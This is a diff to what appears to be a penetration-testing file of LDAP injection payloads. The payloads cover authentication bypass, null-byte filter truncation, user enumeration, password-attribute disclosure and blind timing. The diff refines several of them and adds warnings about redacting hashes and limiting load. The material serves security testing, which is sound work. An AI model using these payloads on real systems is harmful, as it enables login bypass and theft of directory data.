@@ -1,5 +1,7 @@
-// LDAP Injection Payload Generator - Educational Penetration Testing Tool
-// WARNING: For authorized testing and educational purposes only
+// LDAP injection payloads.
+
+const SECRET_DATA = 'Can return password hashes. Stop at proof that the attribute is readable and redact it in your notes.'
+const HEAVY = 'Makes the directory search every entry. Send it once, outside busy hours.'
 
 const LDAP_INJECTION_CATEGORIES = {
   AUTHENTICATION_BYPASS: 'Authentication Bypass',
@@ -27,13 +29,13 @@ const payloads = {
       name: 'Admin bypass with OR',
       description: 'Inject OR condition to bypass authentication',
       payload: `admin)(&)`,
-      explanation: 'Injects (&) which evaluates to TRUE in some LDAP implementations.',
+      explanation: '(&) is the standard always-true filter. Servers that reject extra text after the first filter return an error.',
     },
     {
       name: 'Null byte injection',
-      description: 'Truncate filter with null byte',
-      payload: `admin\x00`,
-      explanation: 'Null byte may truncate the LDAP filter string prematurely in some implementations.',
+      description: 'Cut the filter off after your part',
+      payload: `admin)(&))%00`,
+      explanation: 'Works only where the LDAP library stops reading at a null byte. The %00 must be decoded by the web server.'
     },
     {
       name: 'OR-based admin login',
@@ -53,7 +55,7 @@ const payloads = {
     {
       name: 'Enumerate all users',
       description: 'Return all objects with uid attribute',
-      payload: `*)(uid=*)`,
+      payload: `*)(uid=*`,
       explanation: 'Wildcard uid filter returns all user objects in the directory.',
     },
     {
@@ -76,6 +78,7 @@ const payloads = {
     },
     {
       name: 'Password attribute disclosure',
+      warning: SECRET_DATA,
       description: 'Search for userPassword attribute',
       payload: `*)(userPassword=*`,
       explanation: 'Retrieves objects that have a userPassword attribute set.',
@@ -83,8 +86,8 @@ const payloads = {
     {
       name: 'Admin group members',
       description: 'Find admin group membership',
-      payload: `*)(memberOf=cn=admin`,
-      explanation: 'Looks for users who are members of the admin group.',
+      payload: `*)(memberOf=cn=admins,ou=groups,dc=example,dc=com`,
+      explanation: 'memberOf needs the full group name, so replace it with one from the target.',
     },
   ],
 
@@ -115,6 +118,7 @@ const payloads = {
     },
     {
       name: 'Differential timing test',
+      warning: HEAVY,
       description: 'Large search for timing-based detection',
       payload: `*)(cn=*)(|(cn=a)(cn=b)(cn=c)(cn=d)(cn=e)(cn=f`,
       explanation: 'Larger filter triggers more processing — measurable timing difference in blind scenarios.',
@@ -176,8 +180,8 @@ const payloads = {
     {
       name: 'Null byte',
       description: 'Test null byte handling',
-      payload: `\\00`,
-      explanation: 'LDAP-encodes null byte; may truncate filter in vulnerable implementations.',
+      payload: `%00`,
+      explanation: 'An error or a different result suggests the filter was cut short.'
     },
     {
       name: 'Open parenthesis',
